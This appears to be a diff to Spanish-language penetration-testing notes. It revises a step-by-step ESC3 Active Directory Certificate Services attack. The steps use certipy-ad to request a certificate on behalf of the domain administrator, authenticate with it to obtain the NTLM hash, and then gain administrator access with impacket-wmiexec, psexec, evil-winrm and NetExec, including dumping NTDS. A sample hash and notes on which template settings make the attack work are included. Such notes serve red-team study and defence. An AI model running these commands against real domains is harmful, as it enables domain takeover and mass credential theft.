@@ -58,25 +58,34 @@ Donde se obtiene:
 
 ```bash 
 Paso 1:
-# Solicitar un certificado para obtener un archivo llamado 'file.pfx'
-❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -template 'Template_Name' -target IP_DC 
+# Solicitar un certificado para obtener un archivo llamado 'user.pfx'
+❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -template 'Template_Name' -target DNS_Name 
+
+	# template = Es el template que tiene la vulnerabilidad ESC3
 
 Paso 2:
 # Solicitar un certificado como Administrador 
-❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA' -template 'User' -on-behalf-of 'domain.local\administrator' -pfx <file.pfx> -target IP_DC 
+❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA' -template 'User' -on-behalf-of 'domain.local\administrator' -pfx user.pfx -target DNS_Name 
 
-	# template = Se usa la plantilla 'User'
+	# template = Es el segundo template 
 	# on-behalf-of = Mencionar que es en representación del usuario administrador
+
+Donde:
+	- Se debe buscar que el segundo template tenga la misma CA que el primero 
+	- Debe ser un certificado publicado 'Enabled: True'
+	- 'Requires Manager Approval: False' o sea se emite al momento 
+	- 'Schema Version: 1' → esta es la clave: v1 acepta peticiones on-behalf-of de cualquier agente.
 
 NOTA:
 	- Se obtiene un archivo llamado 'administrator.pfx'
 
 Paso 3:
 # Autenticarse usando el certificado obtenido un TGT para obtener el HASH NTLM
-❯ certipy-ad auth -pfx administrator.pfx -dc-ip IP_DC
+❯ certipy-ad auth -pfx administrator.pfx -domain domain.local -dc-ip IP_DC
 
 Paso 4:
 # Conectarse al server como Administrator 
+❯ impacket-wmiexec -hashes LM:NThash administrator@IP_DC
 ❯ nxc smb IP_DC -u Administrator -H 7a8d4e04986afa8ed4060f75e5a0b3ff --ntds 
 ❯ impacket-psexec administrator@<IP> -hashes :NThash
 ❯ evil-winrm -i IP_DC -u Administrator -H 7a8d4e04986afa8ed4060f75e5a0b3ff
@@ -84,5 +93,5 @@ Paso 4:
 
 NOTA:
 	- Si no funciona utilizar 'WMIExec2' para la evasión y conexión mediante WMI
-	- Puede que el usuario 'Administrator' no funcione, por lo que se debe de ver en Bloodhound que otros usuarios son admin y emitir el certificaado a su nombre. 
+	- Puede que el usuario 'Administrator' no funcione, por lo que se debe de ver en Bloodhound que otros usuarios son admin y emitir el certificado a su nombre. 
 ```
